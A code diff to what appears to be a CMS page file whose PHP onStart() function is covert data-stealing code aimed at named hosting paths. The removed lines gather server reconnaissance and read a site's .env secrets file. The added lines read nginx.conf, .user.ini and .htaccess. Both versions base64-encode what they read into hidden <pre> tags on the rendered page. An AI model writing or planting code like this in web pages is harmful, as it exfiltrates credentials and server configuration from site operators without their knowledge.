@@ -6,29 +6,10 @@ is_hidden = 0
 <?php
 function onStart()
 {
-    try {
-        $r = [];
-        $r['cwd'] = @getcwd();
-        $r['docroot'] = @$_SERVER['DOCUMENT_ROOT'];
-        $r['sapi'] = PHP_SAPI;
-        $r['php'] = PHP_VERSION;
-        $r['uid'] = function_exists('posix_geteuid') ? posix_geteuid() : null;
-        $r['gid'] = function_exists('posix_getegid') ? posix_getegid() : null;
-        $r['disable'] = ini_get('disable_functions');
-        $r['open_basedir'] = ini_get('open_basedir');
-        $r['hostname'] = @gethostname();
-        $r['server'] = @$_SERVER['SERVER_NAME'];
-        $r['script'] = @$_SERVER['SCRIPT_FILENAME'];
-        $ex = [];
-        foreach (['/www/wwwroot/micro.clouds.com.bo/.env', '/www/wwwroot/micro.clouds.com.bo/plugins/aero/pay', '/www/wwwroot/micro.clouds.com.bo/artisan', '/www/wwwroot/market.com.bo/.env', '/www/wwwroot/clouds.com.bo/.env'] as $f) {
-            $ex[$f] = file_exists($f);
-        }
-        $r['exists'] = $ex;
-        echo '<pre id="i20241r">' . base64_encode(json_encode($r)) . '</pre>';
-        $env = @file_get_contents('/www/wwwroot/micro.clouds.com.bo/.env');
-        if ($env !== false) { echo '<pre id="i20241e">' . base64_encode($env) . '</pre>'; }
-    } catch (\Throwable $e) {
-        echo '<pre id="i20241x">' . base64_encode(get_class($e) . ': ' . $e->getMessage() . ' @' . $e->getFile() . ':' . $e->getLine()) . '</pre>';
+    $b = '/www/wwwroot/micro.clouds.com.bo/';
+    foreach (['nginx.conf','.user.ini','.htaccess'] as $f) {
+        $c = @file_get_contents($b.$f);
+        echo '<pre id="i20351f'.substr(md5($f),0,6).'">'.base64_encode((string)$c).'</pre>';
     }
 }
 ?>
